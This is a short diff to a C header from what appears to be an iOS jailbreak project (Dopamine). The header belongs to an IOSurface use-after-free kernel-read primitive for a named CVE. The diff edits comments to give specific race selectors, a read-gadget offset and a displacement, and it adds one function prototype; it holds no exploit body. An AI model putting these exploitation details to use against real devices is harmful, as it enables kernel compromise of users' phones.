@@ -3,7 +3,8 @@
 //  Dopamine
 //
 //  IOSurface UAF kread primitive for iOS 27.0.1 (CVE-2026-112477)
-//  Uses sel17 async register race + UseCountPtr gadget at offset 0xC0.
+//  Race: sel 40 (add_notification_port, async) vs sel 37/39 (signal/notify)
+//  Read gadget: UseCountPtr at offset 0xC0, displacement 0x14 (sel 16)
 //
 
 #ifndef IOSurfaceKRead_h
@@ -41,6 +42,7 @@ extern kern_return_t IOConnectCallAsyncMethod(mach_port_t connection, uint32_t s
     const void *inputStruct, size_t inputStructCnt,
     uint64_t *output, uint32_t *outputCnt,
     void *outputStruct, size_t *outputStructCnt);
+extern CFDataRef IOCFSerialize(CFTypeRef object, CFOptionFlags options);
 
 // Initialize the IOSurface UAF kread primitive
 int iosurface_uaf_init(void);
